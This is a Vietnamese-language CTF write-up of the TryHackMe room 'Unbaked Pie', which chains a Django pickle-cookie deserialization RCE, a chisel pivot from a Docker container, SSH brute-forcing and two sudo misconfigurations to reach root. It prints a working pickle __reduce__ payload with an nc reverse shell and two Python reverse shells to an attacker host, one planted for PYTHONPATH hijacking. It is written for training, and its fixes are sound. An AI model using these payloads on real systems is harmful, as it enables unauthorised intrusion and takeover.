@@ -1,0 +1,184 @@
+---
+title: 'Unbaked Pie'
+description: 'Tính năng tìm kiếm của Django tin tưởng một cookie pickle base64; payload insecure deserialization cho root bên trong một container Docker, một mật khẩu SSH yếu chạm tới host, và hai cấu hình sudo sai (một script thay được, rồi một hijack PYTHONPATH/SETENV) leo thang lên root.'
+date: 2026-03-25
+platform: tryhackme
+room: 'Unbaked Pie'
+roomUrl: 'https://tryhackme.com/room/unbakedpie'
+difficulty: medium
+tags:
+  - 'web'
+  - 'rce'
+  - 'docker'
+  - 'password-cracking'
+  - 'privesc'
+  - 'linux'
+  - 'deserialization'
+vulnClasses:
+  - 'insecure deserialization'
+  - 'weak credentials'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải room "Unbaked Pie" trên TryHackMe — một box Linux. Một ứng dụng Django ở port 5003 trao cho bạn một cookie_ **_Python_** **_`pickle`_** _mã hóa base64 rồi deserialize bất cứ thứ gì bạn gửi lại. Đó là thực thi mã từ xa theo đúng thiết kế: payload đáp xuống với quyền_ **\*root bên trong một container Docker\*\***, một mật khẩu SSH crack được chạm tới host thật, và hai luật\* _`sudo`_ _cẩu thả đưa một user quyền thấp lên tận root._
+
+> Unbaked Pie là một bài luyện tập hợp pháp trên TryHackMe; mọi thao tác đều thực hiện trên mục tiêu luyện tập được phép. Mật khẩu crack được và cả hai flag hiển thị dạng `<redacted>` / `THM{<redacted>}` — giá trị thật trên box, được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Port 5003 là một ứng dụng **Django** mà `/search` đặt một cookie **Python** **`pickle`** mã hóa base64 (`search_cookie`) → tạo một object độc hại có `__reduce__` trả về `os.system(...)` và gửi lại làm cookie đó → **RCE với quyền root bên trong một container Docker** → `.bash_history` của container cho thấy `ssh ramsey@172.17.0.1` (host) → **chisel** reverse-forward cổng SSH của host → `hydra` crack mật khẩu SSH yếu của `ramsey` → SSH vào host bằng `ramsey` (user flag) → `sudo -l`: ramsey được chạy `/home/ramsey/vuln.py` với quyền `oliver`, và dù file không ghi được nhưng **thư mục** chứa nó thì ghi được, nên **đổi tên nó và đặt file của mình vào** → shell `oliver` → `oliver` được chạy `/opt/dockerScript.py` với quyền root kèm **`SETENV`** → đặt `PYTHONPATH=/dev/shm` với một `docker.py` độc hại → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+```text
+5003/tcp open  http  WSGIServer 0.2 (Python 3.8.6)   # Django, "[Un]baked"
+```
+
+Bấm qua lại trang web bằng Burp, tính năng **search** nổi bật: sau một `POST /search`, server đặt cookie `search_cookie` mà khi base64-decode ra là một luồng pickle của Python.
+
+### **Lỗ hổng**
+
+Ứng dụng base64-decode rồi `pickle.loads()` cái `search_cookie` do client kiểm soát mà **không ký hay kiểm tra toàn vẹn**. `pickle` của Python không phải một định dạng dữ liệu — nó là một giao thức serialization có thể dựng lại object tùy ý, tức có thể chạy mã tùy ý.
+
+<Callout type="insight">
+
+`pickle` là một ngôn ngữ lập trình thu nhỏ, không phải JSON. Khi một object được unpickle, Python gọi bất cứ thứ gì `__reduce__` trả về — nên kiểm soát luồng byte nghĩa là kiểm soát cái gì được _gọi_. Một class có `__reduce__` trả về `(os.system, ("cmd",))` sẽ chạy `cmd` ngay khoảnh khắc server deserialize nó. Cách sửa không bao giờ là blocklist; mà là đừng bao giờ unpickle dữ liệu không tin cậy.
+
+</Callout>
+
+### **Bước 1 — decode cookie**
+
+```text
+echo 'gASVCAAAAAAAAACMBHRlc3SULg==' | base64 -d | xxd | head
+# \x80\x04 ... 'test'  -> một pickle của chuỗi "test"
+```
+
+Vậy server round-trip một pickle mà nó tin tưởng. Đã đến lúc đút cho nó một pickle của chúng ta.
+
+### **Bước 2 — pickle RCE → root trong container**
+
+Tạo một object có `__reduce__` chạy một lệnh, pickle nó, base64 nó, rồi gửi lại làm `search_cookie` trên một `GET /search`. Đầu tiên chứng minh thực thi bằng một ICMP ping, sau đó thay bằng reverse shell:
+
+```text
+import os, pickle
+from base64 import b64encode
+
+class Exploit:
+    def __reduce__(self):
+        cmd = "rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $ATTACKER_IP 4444 >/tmp/f"
+        return (os.system, (cmd,))
+
+cookie = b64encode(pickle.dumps(Exploit())).decode()
+# requests.get("http://$IP:5003/search", cookies={"search_cookie": cookie})
+```
+
+```text
+nc -lvnp 4444
+# uid=0(root)  hostname 8b39a559b296  (có /.dockerenv) -> root BÊN TRONG một container
+```
+
+### **Bước 3 — pivot ra khỏi container → host dưới quyền ramsey**
+
+Lịch sử lệnh của root trong container làm lộ đường lên host:
+
+```text
+cat ~/.bash_history        # ... ssh ramsey@172.17.0.1
+nc -zv 172.17.0.1 1-65535  # 22, 5003 mở trên host
+```
+
+`db.sqlite3` của Django chỉ chứa các hash admin `pbkdf2_sha256` không crack nổi — ngõ cụt. Thay vào đó, tunnel cổng SSH của host về bằng **chisel** rồi brute `ramsey`:
+
+```text
+# attacker
+./chisel server --reverse -p 8888
+# container
+./chisel client $ATTACKER_IP:8888 R:127.0.0.1:8889:172.17.0.1:22
+# attacker: cổng SSH của host giờ ở 127.0.0.1:8889
+hydra -l ramsey -P rockyou.txt ssh://127.0.0.1 -s 8889   # ramsey : <redacted>
+ssh ramsey@127.0.0.1 -p 8889
+cat user.txt               # THM{<redacted>}
+```
+
+### **Bước 4 — sudo đổi-tên-và-thay → oliver**
+
+```text
+sudo -l
+# (oliver) /usr/bin/python /home/ramsey/vuln.py
+```
+
+`vuln.py` thuộc `root:ramsey` và không ghi được — nhưng nó nằm trong **thư mục home của chính ta**, nơi ta _ghi được_. Đổi tên một file không cần quyền ghi trên file, chỉ cần quyền ghi trên thư mục, nên dẹp nó sang một bên và đặt file của mình:
+
+```text
+mv vuln.py 1.py
+cat > vuln.py <<'EOF'
+import socket,subprocess,os
+s=socket.socket(); s.connect(("$ATTACKER_IP",4445))
+os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2)
+subprocess.call(["/bin/sh","-i"])
+EOF
+sudo -u oliver python /home/ramsey/vuln.py   # -> shell as oliver
+# id -> uid=1002(oliver) groups=...,1003(sysadmin)
+```
+
+### **Bước 5 — hijack PYTHONPATH / SETENV → root**
+
+```text
+sudo -l
+# (root) SETENV: NOPASSWD: /usr/bin/python /opt/dockerScript.py
+cat /opt/dockerScript.py
+# import docker ...
+```
+
+Script này làm `import docker`, và `SETENV` cho phép ta giữ một biến môi trường qua `sudo`. Trỏ `PYTHONPATH` vào một thư mục chứa `docker.py` của ta, và Python import _cái đó_ với quyền root:
+
+```text
+cat > /dev/shm/docker.py <<'EOF'
+import socket,subprocess,os
+s=socket.socket(); s.connect(("$ATTACKER_IP",4446))
+os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2)
+subprocess.call(["/bin/sh","-i"])
+EOF
+sudo PYTHONPATH=/dev/shm/ python /opt/dockerScript.py   # import docker -> file của ta -> root
+cat /root/root.txt         # THM{<redacted>}
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Deserialize một pickle do kẻ tấn công kiểm soát là thực thi mã từ xa không cần xác thực, ngay lập tức với quyền root trong container. Một cổng SSH của host có thể chạm tới với mật khẩu yếu biến việc chiếm container thành truy cập host, và hai luật `sudo` — một script trong thư mục ghi được và một interpreter có thể inject `SETENV`/`PYTHONPATH` — lần lượt trao shell quyền cao hơn, kết thúc ở root.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không bao giờ** **`pickle.loads()`** **dữ liệu không tin cậy.** Dùng JSON hoặc một định dạng chỉ-dữ-liệu khác, và ký/xác minh cookie (ví dụ `itsdangerous`). Trạng thái thuộc về server, không phải một blob do client kiểm soát.
+- **Coi ranh giới container là thật.** Đừng chạy app với quyền root, và đừng để SSH của host chỉ cách một mật khẩu yếu so với container.
+- **Dùng SSH chỉ bằng khóa** hoặc mật khẩu mạnh để brute force thất bại.
+- **Sửa các luật sudo.** Trỏ chúng tới script tuyệt đối, không ghi được, trong thư mục không ghi được; không bao giờ cấp `SETENV`; và không bao giờ để một interpreter chạy qua sudo kế thừa `PYTHONPATH`.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Một cookie pickle là RCE.** base64 + `pickle` trên đường truyền nghĩa là "chạy mã của tôi" ngay khi server tin nó.
+- **Container mặc định không phải ranh giới tin cậy.** Root trong container cộng SSH host chạm tới được là một vụ chiếm host chỉ chờ xảy ra.
+- **Đổi tên cần thư mục, không cần file.** Một script chạy qua sudo mà bạn không sửa được vẫn là của bạn nếu thư mục của nó ghi được.
+- **Sudo trên một interpreter là sudo trên mọi thứ nó import.** `SETENV` + `PYTHONPATH` biến một lần import thành một root shell.
+
+Unbaked Pie là một tour gọn gàng từ web tới root: deserialization, pivot qua container, và lạm dụng sudo/interpreter. Cảm ơn bạn đã đọc.
